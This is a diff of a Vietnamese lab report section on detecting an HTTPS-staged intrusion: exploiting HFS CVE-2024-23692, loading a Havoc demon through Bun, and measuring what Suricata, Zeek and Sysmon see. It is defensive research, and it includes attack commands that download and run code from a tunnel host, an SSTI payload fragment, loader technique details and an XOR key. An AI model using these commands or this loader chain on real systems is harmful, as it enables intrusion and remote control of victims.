@@ -3,8 +3,10 @@
 Bổ sung chương 4, **sau mục 4.8** (báo cáo hiện có 4.1–4.8: 4.7 "Phát hiện SYN flood",
 4.8 "Điều tra lỗi 502 và quản lý case"), nên mục này đánh số **4.9**. Phần "Ghi chú cho người duyệt" không đưa vào báo cáo.
 
-Ảnh dùng: `evidence/s7-03-poc.png` … `evidence/s7-07-so-alerts.png` (Hình 4.9-1…4.9-5). Số liệu chi tiết:
-`src/scenarios/s7/doc-4.7.md`, `readme.md`, `evidence/s7-findings.md`.
+Ảnh dùng: `evidence/s7-03-poc.png` … `evidence/s7-06-whoami.png` (Hình 4.9-1…4, lần chạy 1) và
+`evidence/s7-08-so-alerts-tls.png`, `evidence/s7-09-hunt-sysmon-cmd.png`, `evidence/s7-10-hunt-sysmon-curl.png`,
+`evidence/s7-11-hunt-sysmon-bun.png` (Hình 4.9-5…8, lần chạy 2). Số liệu chi tiết: `src/scenarios/s7/readme.md`,
+`evidence/s7-findings.md`.
 
 ---
 
@@ -12,133 +14,210 @@ Bổ sung chương 4, **sau mục 4.8** (báo cáo hiện có 4.1–4.8: 4.7 "Ph
 
 ### 4.9.1. Mục tiêu
 
-Khi kẻ tấn công đưa **toàn bộ hạ tầng** (file server + C2) ra sau **HTTPS** (Cloudflare Quick Tunnel), câu hỏi đặt ra
+Khi kẻ tấn công đưa **file staging** ra sau **HTTPS** (Cloudflare Quick Tunnel) và dùng **C2 Havoc** qua TLS, câu hỏi đặt ra
 cho người phòng thủ là: cảm biến mạng còn thấy gì, và agent trên máy thấy gì? Kịch bản này trả lời bằng một chuỗi
 xâm nhập thật: khai thác web server **HFS 2.3m** trên Windows 10 (CVE-2024-23692), nạp C2 **Havoc** bằng **Bun**
 (runtime JavaScript có chữ ký số — BYOSI), rồi kiểm tra session qua HTTPS.
 
 - Nạn nhân: **Windows 10** (DESKTOP-A0IFTCS) chạy HFS 2.3m cổng 80, Sysmon + Elastic Agent.
-- Kẻ tấn công: **Ubuntu 24.04 WSL2** trên chính máy host (không dùng Kali); staging + C2 public qua Cloudflare tunnel.
-- Câu hỏi điều tra: khi mọi thứ đi HTTPS thì **Suricata/Zeek/PCAP** còn bắt được gì (DNS? TLS metadata? nội dung?),
-  và **Sysmon/Elastic Agent** thấy gì (command line, tiến trình)?
+- Kẻ tấn công: **Ubuntu 24.04 WSL2** trên chính máy host (không dùng Kali); staging qua Cloudflare Quick Tunnel, C2 Havoc HTTPS trực tiếp trên VMnet2.
+- Câu hỏi điều tra: khi staging và C2 đều dùng HTTPS thì **Suricata/Zeek/PCAP** còn bắt được gì (DNS? TLS metadata? nội dung?), và **Sysmon/Elastic Agent** thấy gì (command line, tiến trình, hash)?
 
 Kỹ thuật ATT&CK: **T1190** Exploit Public-Facing Application; **T1059.007** JavaScript (Bun); **T1105** Ingress Tool
 Transfer; **T1071.001** Web Protocols; **T1573** Encrypted Channel.
 
-### 4.9.2. Ngữ cảnh và Mô hình triển khai
+### 4.9.2. Ngữ cảnh và mô hình triển khai
 
 Lab dùng hai dải: **VMnet2** `192.168.100.0/24` — cảm biến ens224 thấy mọi gói trên dải này; và **VMnet8**
-`192.168.182.0/24` — nạn nhân dùng NIC này làm **default route** ra Internet (gateway `192.168.182.2`) và tới
-Elasticsearch/Fleet. Nạn nhân có NIC VMnet2 tĩnh `192.168.100.130/24` (DNS `192.168.100.1`) — DNS query vì vậy đi
-qua NIC VMnet2 → cảm biến thấy; còn **TLS/HTTPS tới Cloudflare đi theo default route VMnet8 (NAT)** → cảm biến
-**không** thấy.
+`192.168.182.0/24` — dùng cho quản trị, Elastic Agent/Fleet và tới Security Onion `192.168.182.10`. Để kiểm chứng
+khả năng thấy TLS, kịch bản được chạy hai lần trong ngày 02/01/2027:
+
+- **Lần chạy 1 (10:30–11:14 giờ VN):** Windows 10 dùng default gateway `192.168.182.2` (VMnet8); TLS ra Internet đi theo đường này nên không qua ens224. Kết quả: 89 alert/6 nhóm và `zeek.ssl` = 0; Hình 4.9-1…4 lấy từ lần chạy này.
+- **Lần chạy 2 (13:58–14:03 giờ VN, tức 06:58–07:03Z):** default gateway chuyển sang `192.168.100.1` (VMnet2); host Windows làm NAT cho `192.168.100.0/24` (forwarding VMnet2, Wi-Fi và WSL). VMnet8 vẫn giữ địa chỉ `192.168.182.130` và DNS `192.168.182.2` nhưng bỏ default gateway, đủ để Elastic Agent tới `192.168.182.10`. Lần này staging dùng tunnel mới `completed-instantly-plenty-sydney.trycloudflare.com`; Hình 4.9-5…8 lấy từ lần chạy này.
 
 | Thành phần | Vai trò |
 |---|---|
-| Windows 10 (192.168.100.130 / 192.168.182.130) | HFS :80, Sysmon + Elastic Agent, Default route qua VMnet8 |
-| Security Onion (192.168.182.10, ens224) | Suricata, Zeek, PCAP trên VMnet2 |
-| WSL2 Ubuntu 24.04 (172.22.72.179) | attacker: PoC HFS, staging :8080, Havoc :443 |
-| Cloudflare Quick Tunnel | staging `https://<x>.trycloudflare.com` → localhost:8080; C2 `https://<y>.trycloudflare.com` → 172.22.72.179:443 |
+| Windows 10 (192.168.100.130 / 192.168.182.130) | HFS :80, Sysmon + Elastic Agent; default route qua VMnet2 (lần 2); VMnet8 giữ kết nối Fleet/SO |
+| Security Onion (192.168.182.10, ens224) | Suricata, Zeek, PCAP trên dải VMnet2; quản trị qua VMnet8 |
+| WSL2 Ubuntu 24.04 (172.22.72.179) | attacker: PoC HFS, staging :8080, Havoc HTTPS :443 |
+| Host NAT trên Windows | NAT cho 192.168.100.0/24 ra Internet; forwarding VMnet2 + Wi-Fi + WSL |
+| Cloudflare Quick Tunnel | staging `https://completed-instantly-plenty-sydney.trycloudflare.com` → localhost:8080 |
+| Havoc HTTPS listener | `https://172.22.72.179:443` (HostBind/Hosts = 172.22.72.179), C2 trực tiếp qua VMnet2 |
 
 **Mô hình:** kẻ tấn công gọi PoC tới `http://192.168.100.130/?search=...` (HTTP plaintext trên VMnet2 → cảm biến thấy
-request khai thác); sau đó mọi thứ (tải stage/bun/loader/shellcode và C2) đều là **HTTPS tới Cloudflare**
-(qua hostname tunnel).
+request khai thác); `stage.bat`, Bun, loader và shellcode được tải qua **HTTPS** tới hostname Cloudflare; Demon kết nối
+**HTTPS trực tiếp** tới C2 `172.22.72.179:443`. Traffic của Elastic Agent tới Fleet/SO đi qua VMnet8 nên không đi qua ens224.
+DNS của máy gồm `192.168.100.1` (VMnet2) và `192.168.182.2` (VMnet8); trong lần chạy 2, DNS `.100.1` không phản hồi và
+Windows phân giải tên qua `.182.2`, nhưng các truy vấn gửi tới `.100.1` vẫn phát ra trên VMnet2 (xem 4.9.5).
 
 ### 4.9.3. Quy trình triển khai
 
 #### 4.9.3.1. Chuẩn bị nạn nhân
 
-Cài HFS 2.3m, bật Server cổng 80 dưới user `windows`. Giữ Sysmon + Elastic Agent. License trial Elastic hết hạn
-29/12/2026 nên Elastic Defend không còn sinh alert trong lần chạy 02/01; phần "agent" của kịch bản vì vậy dựa
-vào Sysmon và `endpoint.events.process`.
+Cài HFS 2.3m, bật Server cổng 80 dưới user `windows`. Giữ Sysmon + Elastic Agent. License trial Elastic hết hạn 29/12/2026
+nên Elastic Defend không còn sinh alert trong lần chạy 02/01; Elastic Agent vẫn gửi log (bản ghi mới nhất trong cửa sổ
+quan sát: 07:17:45Z), còn phần telemetry chi tiết của chuỗi đến từ Sysmon. Lần chạy 2, Windows 10 có hai NIC: Ethernet0
+`192.168.182.130/24` (VMnet8, không default gateway) và Ethernet1 `192.168.100.130/24` (VMnet2, gateway `192.168.100.1`).
 
-#### 4.9.3.2. Hạ tầng tấn công qua Cloudflare tunnel
+#### 4.9.3.2. Hạ tầng tấn công: staging qua Cloudflare, C2 Havoc HTTPS trực tiếp
 
 Trên WSL2:
 
     cd ~/s7stage && python -m http.server 8080           # staging
     cloudflared tunnel --url http://localhost:8080        # staging tunnel
-    cloudflared tunnel --url https://172.22.72.179:443    # C2 (Havoc)
 
-Cloudflare trả về hai hostname dạng `https://<...>.trycloudflare.com` — một cho staging, một cho C2.
+Cloudflare trả về hostname staging dạng `https://<...>.trycloudflare.com`; lần chạy 2 dùng
+`https://completed-instantly-plenty-sydney.trycloudflare.com`. `stage.bat` có **một biến** `BASE` (URL tunnel staging) —
+mỗi lần tạo tunnel mới chỉ sửa dòng này; `bun_loader.js` nhận URL shellcode qua `process.argv[2]`; `stage.bat` tự detach,
+chống chạy chồng và tự xoá lock quá 120s.
 
-Havoc listener: **Hosts = hostname tunnel C2**, PortBind/PortConn 443; sinh Demon từ listener → `demon.x64.bin` →
-`xor_pack.py` → `demon.x64.bin.xor` (XOR key `S7K3y-2026`). `stage.bat` có **một biến** `BASE` (URL tunnel staging) —
-mỗi lần tạo tunnel mới chỉ sửa dòng này; `bun_loader.js` nhận URL shellcode qua `process.argv[2]`; `stage.bat` tự
-detach + chống chạy chồng + tự xoá lock quá 120s.
+Havoc dùng listener HTTPS: **HostBind/Hosts = 172.22.72.179**, **PortBind/PortConn = 443**, `Secure = true`; Demon sinh từ
+listener → `demon.x64.bin` → `xor_pack.py` → `demon.x64.bin.xor` (XOR key `S7K3y-2026`). Khác với staging, **C2 không đi
+qua Cloudflare tunnel**: Demon kết nối trực tiếp `https://172.22.72.179:443` qua VMnet2. Nhờ vậy, trong lần chạy 2, chứng
+chỉ TLS của Havoc nằm trên đường của ens224 và bị Suricata bắt; nếu C2 đi qua Cloudflare, cảm biến chỉ thấy TLS tới
+Cloudflare và SNI `trycloudflare`, không thấy chứng chỉ Havoc.
 
-#### 4.9.3.3. Khai thác và cài C2 (HTTPS)
+#### 4.9.3.3. Khai thác và nạp C2 (HTTPS)
 
-1. PoC gửi **1 request GET** tới HFS (SSTI CVE-2024-23692): tham số `cmd=cmd /c curl.exe -s -o C:\Users\windows\stage.bat https://<staging>.trycloudflare.com/stage.bat`, `search=...{.exec|{.?cmd.}|timeout=15|out=abc.}{.break.}`.
-2. `stage.bat` tải (HTTPS) Bun + loader + shellcode; chạy `bun.exe run bun_loader.js https://<staging>.trycloudflare.com/demon.x64.bin.xor`.
-3. Bun FFI giải mã XOR, `VirtualAllocExNuma` RWX, `memcpy`, gọi shellcode qua callback `EnumUILanguagesW`.
-4. Demon kết nối C2 qua **HTTPS** tới hostname tunnel C2.
+1. PoC gửi **1 request GET** tới HFS (SSTI CVE-2024-23692) chứa lệnh `cmd /c curl -s -o C:\Users\windows\stage.bat https://completed-instantly-plenty-sydney.trycloudflare.com/stage.bat`.
+2. `stage.bat` tải (HTTPS) Bun, `bun_loader.js`, `run_bun.bat`, rồi chạy `bun.exe run bun_loader.js https://.../demon.x64.bin.xor`.
+3. Bun dùng FFI giải mã XOR, `VirtualAllocExNuma` vùng RWX, `memcpy`, gọi shellcode qua callback `EnumUILanguagesW`.
+4. Demon kết nối C2 qua **HTTPS trực tiếp** tới `172.22.72.179:443`; trong lần chạy 2, agent Havoc **37FAD510** đăng ký lúc 07:02:49Z, `whoami` (BOF) lúc 07:02:57Z.
 
-*Hình 4.9-1: PoC HFS — `--show` trả `desktop-a0iftcs\windows` (evidence/s7-03-poc.png).*
-*Hình 4.9-2: Log staging — các GET qua HTTPS tunnel (evidence/s7-04-flow.png).*
+*Hình 4.9-1: PoC HFS lần chạy 1 — lệnh whoami trả về desktop-a0iftcs\windows (evidence/s7-03-poc.png).*
+*Hình 4.9-2: Log staging lần chạy 1 — các GET /stage.bat, /bun_loader.js, /run_bun.bat và /demon.x64.bin.xor (evidence/s7-04-flow.png).*
 
 #### 4.9.3.4. Kiểm tra session C2
 
-Havoc client: Agent **34F90928** authenticated as `DESKTOP-A0IFTCS\windows`, Internal `192.168.182.130`, Process
-`bun.exe\7116`. Các hành động (giờ hiển thị GMT+7): `screenshot` 10:59:22; `download C:\Users\windows\bun_loader.js`
-(1,82 kB); `whoami` (BOF, không tạo cmd.exe) 11:13:20; `bofbelt` 11:14:14 (Win10 Education 19045, IsLocalAdmin, High
-Mandatory Level, AV/EDR: Windows Defender + Elastic Security, UAC bật).
+**Lần chạy 1.** Havoc client: Agent **34F90928** authenticated as `DESKTOP-A0IFTCS\windows`, Internal `192.168.182.130`,
+External `172.22.64.1`, Process `bun.exe\7116`. Các hành động (giờ VN): `screenshot` 10:59:22; `download
+C:\Users\windows\bun_loader.js` (1,82 kB); `whoami` (BOF, không tạo cmd.exe) 11:13:20; `bofbelt` 11:14:14 (Win10 Education
+19045, IsLocalAdmin, High Mandatory Level, AV/EDR: Windows Defender + Elastic Security, UAC bật). ExternalIP `172.22.64.1`
+cho thấy C2 lần này đến từ gateway WSL/host (VMnet8), không qua ens224.
 
-*Hình 4.9-3: Havoc client — session bun.exe PID 7116 + screenshot (evidence/s7-05-session-download.png).*
-*Hình 4.9-4: Havoc console — session 34F90928, download bun_loader.js, whoami (evidence/s7-06-whoami.png).*
+**Lần chạy 2.** Agent **37FAD510** xuất hiện trong teamserver: `bun.exe` PID **8828**, ExternalIP **192.168.100.130**,
+Internal `192.168.182.130`, elevated. Đăng ký 07:02:49Z; `whoami` (BOF) 07:02:57Z. ExternalIP `192.168.100.130` cho thấy C2
+đến trực tiếp từ NIC VMnet2 (không NAT), khớp với thời điểm alert Havoc TLS xuất hiện (07:02:50Z). Số liệu agent 37FAD510
+lấy từ teamserver log/DB; Hình 4.9-3, 4.9-4 minh hoạ session lần chạy 1.
+
+*Hình 4.9-3: Havoc client lần chạy 1 — agent 34F90928, bun.exe PID 7116, danh sách agent và ảnh chụp màn hình (evidence/s7-05-session-download.png).*
+*Hình 4.9-4: Havoc console lần chạy 1 — agent 34F90928, download bun_loader.js và whoami (evidence/s7-06-whoami.png).*
 
 #### 4.9.3.5. Truy vấn kiểm chứng (Hunt/ES)
 
+    event.dataset: "zeek.ssl" and source.ip: 192.168.100.130
+    event.dataset: "zeek.conn" and source.ip: 192.168.100.130
+      and destination.port: 443
     event.dataset: "zeek.dns" and dns.query.name: *trycloudflare*
-    event.dataset: "zeek.ssl" and source.ip: 192.168.100.130          → 0
-    event.dataset: "zeek.conn" and source.ip: 192.168.100.130 and destination.port: 443 → 0
-    rule.name: "ET INFO Observed DNS Query to Commonly Abused Cloudflare Domain (trycloudflare.com)" → 5
-    rule.name: "ET WEB_SPECIFIC_APPS Rejetto HTTP File Server Template Injection (CVE-2024-23692)" → 24
-    event.code: 1 and process.command_line: *trycloudflare*           (Sysmon)
+    rule.name: "ET ATTACK_RESPONSE Havoc/Sliver Framework TLS
+      Certificate Observed"
+    rule.name: "ET HUNTING TryCloudFlare Domain in TLS SNI"
+    rule.name: "ET WEB_SPECIFIC_APPS Rejetto HTTP File Server Template
+      Injection (CVE-2024-23692)"
+    event.code: 1 and process.name: "bun.exe"
+    event.code: 1 and process.command_line: *trycloudflare*
+
+Trong lần chạy 2, truy vấn `zeek.ssl` trả về bản ghi TLS từ nạn nhân (lần 1 bằng 0); các alert TLS SNI và Havoc TLS
+nằm trong Hình 4.9-5.
 
 ### 4.9.4. Kết quả và đánh giá
 
-Số liệu đo ngày **02/01/2027** (các mốc UTC trong ngoặc), lọc theo nạn nhân 192.168.100.130 (nguồn hoặc đích):
+Đo ngày **02/01/2027**; các mốc UTC. Kết quả dưới đây là **lần chạy 2** (default route VMnet2); lần chạy 1 dùng làm đối chứng.
 
-| Lớp | Thấy gì | Số liệu / bằng chứng |
+| Hạng mục | Lần chạy 1 — HTTPS theo default route VMnet8 | Lần chạy 2 — HTTPS qua VMnet2 (host NAT) |
 |---|---|---|
-| Network — DNS | **Thấy** truy vấn DNS tới `sperm-buys-spouse-does.trycloudflare.com` | 5 bản ghi `zeek.dns` (03:30:44–03:34:55Z); 5 alert Suricata *ET INFO Observed DNS Query to Commonly Abused Cloudflare Domain* |
-| Network — khai thác | **Thấy** request HFS đi HTTP plaintext trên VMnet2 | 24 alert *ET CVE-2024-23692*, 25 *Rejetto HTTP File Server Response*, 17 *SimpleHTTP ServerBanner*, 16 *curl User-Agent to Dotted Quad*, 2 *PowerShell NoProfile…* — tổng **89 alert / 6 nhóm** (cửa sổ 1 giờ; các alert 03:21–03:54Z) |
-| Network — TLS/HTTPS | **Không thấy** nội dung, thậm chí không có bản ghi TLS | `zeek.ssl` = 0 (cả ngày 02/01), `zeek.conn` port 443 từ nạn nhân = 0 — vì HTTPS đi default route VMnet8 |
-| Agent — Sysmon | **Thấy** command line và tiến trình | `cmd /c curl -s -o C:\Users\windows\stage.bat https://…trycloudflare.com/stage.bat`; `curl.exe`; `bun.exe run bun_loader.js …`; các process event `endpoint.events.process` vẫn ghi |
-| Agent — lệnh qua BOF | **Không** sinh command line mới (không có tiến trình con) | `whoami`/`bofbelt` chạy trong `bun.exe` — Sysmon không thấy; cần alert hành vi/EDR mới thấy |
-| C2 session | Havoc: Agent 34F90928, `bun.exe\7116`, Internal 192.168.182.130 | screenshot, download bun_loader.js 1,82 kB, whoami (High Mandatory Level) |
+| SO Alerts | 89 alert / 6 nhóm; không có nhóm TLS | 106 alert / 7 nhóm; 3 Havoc TLS + 18+18 TLS SNI (Hình 4.9-5) |
+| TLS trên ens224 | `zeek.ssl` = 0; `zeek.conn` 443 = 0 | `zeek.ssl` có bản ghi; TLS SNI trycloudflare + chứng chỉ Havoc |
+| C2 agent — ExternalIP | 34F90928: `172.22.64.1` | 37FAD510: `192.168.100.130` |
+| Hệ quả | Cảm biến mù với HTTPS | Thấy TLS metadata/cert; **không thấy nội dung** |
 
-*Hình 4.9-5: SO Alerts 1 giờ — 89 alert / 6 nhóm (evidence/s7-07-so-alerts.png).*
+Các bản ghi `zeek.ssl`/`zeek.conn` còn gồm TLS nền của Windows; bằng chứng tấn công là các alert TLS SNI trycloudflare và
+chứng chỉ Havoc.
+
+| Lớp | Thấy gì (lần chạy 2) | Số liệu / bằng chứng |
+|---|---|---|
+| Network — DNS | Thấy truy vấn DNS tới miền trycloudflare gửi tới DNS `192.168.100.1` trên VMnet2 | 26 alert DNS (Hình 4.9-5); DNS `.100.1` không trả lời nên tên được phân giải qua `.182.2` (VMnet8) |
+| Network — khai thác HFS | Thấy request/response HTTP plaintext (SSTI CVE-2024-23692) trên VMnet2 | 16 alert CVE-2024-23692, 21 alert Rejetto response, 4 alert curl User-Agent (Hình 4.9-5) |
+| Network — TLS staging | Thấy TLS tới Cloudflare, SNI `trycloudflare` | 18 alert `TryCloudFlare Domain in TLS SNI` + 18 alert `trycloudflare .com Domain in TLS SNI` (Hình 4.9-5) |
+| Network — TLS C2 | Thấy chứng chỉ TLS của Havoc/Sliver; **không thấy nội dung** | 3 alert `Havoc/Sliver Framework TLS Certificate Observed` (Hình 4.9-5); nguồn `172.22.72.179:443` → `192.168.100.130:63672` lúc 07:02:50Z; TLS vẫn mã hoá |
+| Agent — Sysmon | Thấy command line, PID/parent, hash, user, integrity của chuỗi HFS → cmd → curl → bun | 3 ảnh Hunt (Hình 4.9-6…8); chi tiết ở bảng telemetry bên dưới |
+| Agent — Elastic Defend/Agent | Không có alert Defend; endpoint events không phủ chuỗi | Elastic Defend 0 alert (license hết hạn 29/12/2026); `endpoint.events` ghi 1.261 event trong 06:45–07:15Z nhưng dừng ở 06:57:34Z, trước khi chuỗi bắt đầu 06:58:11Z; Elastic Agent vẫn gửi log (mới nhất 07:17:45Z) |
+| C2 session | Havoc tạo session mới trên `bun.exe` | Lần 2: Agent 37FAD510, `bun.exe` PID 8828, ExternalIP `192.168.100.130`, `whoami` BOF 07:02:57Z; lần 1: Agent 34F90928, `bun.exe` PID 7116 (Hình 4.9-3, 4.9-4) |
+
+*Hình 4.9-5: SO Alerts (cửa sổ 1 giờ) — 106 alert / 7 nhóm, 40 Critical/High, có 3 alert Havoc/Sliver TLS Certificate và 18+18 alert TLS SNI trycloudflare (evidence/s7-08-so-alerts-tls.png).*
+
+Telemetry Sysmon của lần chạy 2 (Hunt, giờ UTC) được tóm tắt trong bảng dưới; Hình 4.9-6…8 là ảnh Hunt tương ứng.
+
+| Tiến trình | Chuỗi tiến trình và thời điểm (UTC) | Trường telemetry nổi bật |
+|---|---|---|
+| cmd.exe (PID 9212) | HFS `hfs.exe` (PID 11984) → `cmd.exe` (PID 9212), 07:01:28.832 | `cmd /c curl -s -o C:\Users\windows\stage.bat https://.../stage.bat`; user `windows`; Integrity `High`; SHA256 `36FFFAB2…BC6C` |
+| curl.exe (PID 7064) | `cmd.exe` (PID 9212) → `curl.exe` (PID 7064), 07:01:29.456 | `curl -s -o C:\Users\windows\stage.bat https://.../stage.bat`; curl 8.13.0; user `windows`; Integrity `High`; SHA256 `00CF4D47…F40C` |
+| bun.exe (PID 8828) | `cmd.exe` (PID 4684, `stage.bat --bg`) → `bun.exe` (PID 8828), 07:02:33.492 | `"C:\Program Files\Bun\bun.exe" run "C:\Users\windows\bun_loader.js" "https://.../demon.x64.bin.xor"`; Bun 1.5.0 (Oven); Integrity `High`; SHA256 `19C7F6A9…0734E` |
+
+Hunt còn hiển thị `ProcessGuid`, `LogonId 0x1d57e`, `TerminalSessionId 1`, `FileVersion`/`Company`. Các hash đầy đủ nằm trong
+ba ảnh Hunt; bảng trên rút gọn hash.
+
+*Hình 4.9-6: Hunt Sysmon — cmd.exe PID 9212 (parent hfs.exe 11984) tải stage.bat qua tunnel trycloudflare (evidence/s7-09-hunt-sysmon-cmd.png).*
+*Hình 4.9-7: Hunt Sysmon — curl.exe PID 7064 (parent cmd 9212) tải stage.bat từ cùng URL (evidence/s7-10-hunt-sysmon-curl.png).*
+*Hình 4.9-8: Hunt Sysmon — bun.exe PID 8828 (parent cmd 4684, stage.bat --bg) chạy bun_loader.js và tải demon.x64.bin.xor (evidence/s7-11-hunt-sysmon-bun.png).*
 
 #### 4.9.4.1. Kết luận — network thấy gì
 
-Với HTTPS, network **không còn thấy nội dung** (không TLS metadata trong lab
-này vì route qua VMnet8), nhưng **không phải tàng hình**: DNS truy vấn tới domain tunnel (5 alert) và request khai
-thác HFS đi plaintext (24 alert CVE + 25 Rejetto response) vẫn bị bắt; nếu nạn nhân đi Internet qua VMnet2/portproxy
-thì cả TLS (SNI, JA3, cert) sẽ hiện.
+Khi TLS đi qua VMnet2, network **thấy TLS metadata**: SNI `trycloudflare` của staging (18+18 alert) và **chứng chỉ TLS
+Havoc/Sliver** của C2 trực tiếp (3 alert); `zeek.ssl` có bản ghi (lần 1 bằng 0). Network **không thấy nội dung**: TLS vẫn
+mã hoá, PCAP chỉ có ciphertext. Sự khác biệt giữa lần 1 và lần 2 cho thấy **route quyết định khả năng quan sát**: cùng
+một chuỗi, nếu TLS đi qua VMnet8 thì ens224 mù; khi đi qua VMnet2 thì thấy. Nếu C2 đặt sau Cloudflare tunnel, cảm biến
+chỉ thấy TLS tới Cloudflare/SNI, không thấy chứng chỉ Havoc; trong lab, C2 Havoc là HTTPS trực tiếp nên chứng chỉ
+Havoc lộ.
 
 #### 4.9.4.2. Kết luận — agent thấy gì
 
-Agent cho biết **phần mà network không thấy**: command line đầy đủ
-(URL tunnel Cloudflare), tiến trình `curl.exe` → `bun.exe`, tham số loader; nhưng lệnh chạy qua BOF trong `bun.exe`
-không sinh command line — Sysmon mù ở đó.
+Agent cho biết **phần mà network không thấy**: command line đầy đủ (URL tunnel, `stage.bat`, `bun_loader.js`,
+`demon.x64.bin.xor`), tiến trình `cmd.exe` → `curl.exe` → `bun.exe`, PID/parent, SHA256, user, Integrity High. Trong lần
+chạy này, Elastic Defend **không có alert** và `endpoint.events` **không phủ chuỗi** (dừng ở 06:57:34Z, trước khi chuỗi bắt
+đầu 06:58:11Z); do license trial hết hạn, không thể đánh giá khả năng EDR khi còn hiệu lực — Sysmon là nguồn thực tế cho
+chuỗi. `whoami`/BOF chạy trong `bun.exe` không sinh command line/tiến trình mới — Sysmon mù ở đó, cần EDR/behavior.
 
 #### 4.9.4.3. Kết luận chung
 
-HTTPS không xoá dấu vết, chỉ chuyển dấu vết ra chỗ khác; **hai lớp bổ sung nhau** — network bắt
-DNS/khai thác plaintext, agent bắt process + command line. Vì vậy không thể chỉ dựa vào một lớp.
+HTTPS không xoá dấu vết, chỉ chuyển dấu vết: network bắt DNS/khai thác plaintext và TLS metadata (SNI, chứng chỉ) khi
+traffic qua cảm biến; agent bắt command line, hash và tiến trình. Vì vậy không thể chỉ dựa vào một lớp. Giới hạn của lần
+chạy: nội dung HTTPS không được giải mã; Elastic Defend hết license; endpoint events có khoảng trống; DNS `.100.1` không
+phản hồi. Cần bảo đảm traffic đi qua sensor và giữ cả telemetry Sysmon lẫn EDR.
 
 ### 4.9.5. Giới hạn
 
-- HTTPS tới Cloudflare đi default route VMnet8 nên cảm biến ens224 **không** có TLS (zeek.ssl = 0, conn 443 = 0);
-  muốn thấy TLS metadata phải dùng portproxy 192.168.100.1:443 → WSL hoặc cho nạn nhân ra Internet qua VMnet2.
-- License Elastic trial hết hạn 29/12/2026 → alert EDR (Defend) không còn trong lần chạy 02/01; phần agent dựa vào
-  Sysmon + endpoint.events.process.
-- Discovery đã chạy (screenshot, whoami, bofbelt, download 1 file); exfil dữ liệu lớn chưa chạy.
+- Nội dung HTTPS không được giải mã; báo cáo chỉ dựa vào DNS, alert và TLS metadata. `zeek.ssl` trong cửa sổ kiểm tra
+  không có SNI/JA3 (trường rỗng); SNI `trycloudflare` được ghi nhận qua alert Suricata `... TLS SNI`. Báo cáo không kết
+  luận dựa trên JA3.
+- License Elastic trial hết hạn 29/12/2026 → Elastic Defend không có alert; `endpoint.events` dừng ở 06:57:34Z, không phủ
+  chuỗi bắt đầu 06:58:11Z; Elastic Agent vẫn gửi log. Không thể đánh giá khả năng phát hiện của EDR khi còn license.
+- DNS server `192.168.100.1` của host không phản hồi; Windows phân giải tên qua `192.168.182.2` (VMnet8). Cảm biến vẫn thấy
+  các truy vấn DNS gửi tới `.100.1` phát ra trên VMnet2 (26 alert) nhưng không thấy phản hồi. Muốn thấy đủ DNS và TLS trên
+  VMnet2 cần DNS server hoạt động trên dải này.
+- Discovery đã chạy ở lần 1 (screenshot, whoami, bofbelt, download 1 file); exfil dữ liệu lớn chưa chạy.
+- Kịch bản không đo trường hợp C2 đi qua Cloudflare tunnel; lần chạy này C2 Havoc là HTTPS trực tiếp. Khi C2 nằm sau
+  Cloudflare, dự kiến cảm biến chỉ thấy SNI/cert Cloudflare, không thấy chứng chỉ Havoc.
 
 ## Ghi chú cho người duyệt (không đưa vào báo cáo)
 
-- Số liệu lấy từ ES trên sensor 192.168.182.10 ngày 02/01/2027; số alert SO: 89 (6 nhóm) trong 1 giờ; zeek.dns 5
-  bản ghi domain trycloudflare; zeek.ssl 0 và zeek.conn 443 = 0.
-- Đây là mục trả lời yêu cầu "mô phỏng HTTPS: network thấy gì, agent thấy gì" (ticket giải trình).
+- Số liệu lấy từ SO/ES ngày 02/01/2027. Lần 1: 03:30–04:14Z, 89 alert/6 nhóm, `zeek.ssl` = 0, agent 34F90928
+  (ExternalIP 172.22.64.1). Lần 2: 06:58–07:03Z, SO Alerts 106 alert/7 nhóm/40 Critical-High (Hình 4.9-5),
+  agent 37FAD510 (ExternalIP 192.168.100.130); 06:50–07:10Z có 358 bản ghi `zeek.ssl` từ 192.168.100.130.
+- Ảnh SO Alerts được chụp khi cửa sổ 1 giờ hiển thị 106 alert; truy vấn ES lại sau đó trong cùng cửa sổ cho số lớn hơn
+  (293 alert) do dữ liệu được nạp bù trong lúc ES phục hồi. Báo cáo dùng số trên ảnh chụp; các số 3 Havoc,
+  18+18 TLS SNI, 26 DNS, 16 CVE, 21 Rejetto response, 4 curl đều khớp Hình 4.9-5.
+- Ảnh 4.9-1…4 là lần chạy 1; ảnh 4.9-5…8 là lần chạy 2. Agent 37FAD510 của lần 2 chưa có ảnh client Havoc — xác nhận
+  bằng teamserver log/DB: HostBind/Hosts 172.22.72.179, PortBind/PortConn 443, `bun.exe` PID 8828, đăng ký 07:02:49Z,
+  `whoami` BOF 07:02:57Z.
+- Cấu hình C2: listener đang dùng là `meow` — HTTPS `https://172.22.72.179:443` (Hosts = 172.22.72.179), tức C2
+  **trực tiếp**, không phải tunnel. Staging mới là `https://completed-instantly-plenty-sydney.trycloudflare.com`. Bản nháp
+  cũ ghi C2 qua Cloudflare tunnel là không khớp với cấu hình/alert hiện tại và đã được sửa trong mục 4.9.
+- Sysmon (06:58–07:05Z): 447 event.code 1 (Process Create) + 456 event.code 5 (Process Terminate); `cmd.exe` PID 9212,
+  `curl.exe` PID 7064, `bun.exe` PID 8828; hash đầy đủ:
+  cmd 36FFFAB256A48C6FB76A4D1199193195E7707E9019414AC87572C3DBC810BC6C;
+  curl 00CF4D4700642EE5D0B3496A2F9720714249A2DDC49B59A55A03F2047EB6F40C;
+  bun 19C7F6A954E07AF88D7BD7DBBEF6FC8F77A361A2DBD0D1D96F45CB45D0734E.
+- Elastic: `endpoint.events` 1.261 event (06:45–07:15Z), event cuối 06:57:34Z; Elastic Defend alerts = 0; bản ghi
+  `elastic_agent` mới nhất 07:17:45Z. DNS `.100.1` timeout (nslookup), `.182.2` phân giải được; 26 alert DNS trên ảnh.
+- Snapshot ổn định đã tạo: Windows 10 và Security Onion `S7-TLS-ready-2027-01-02` (host NAT không nằm trong snapshot).
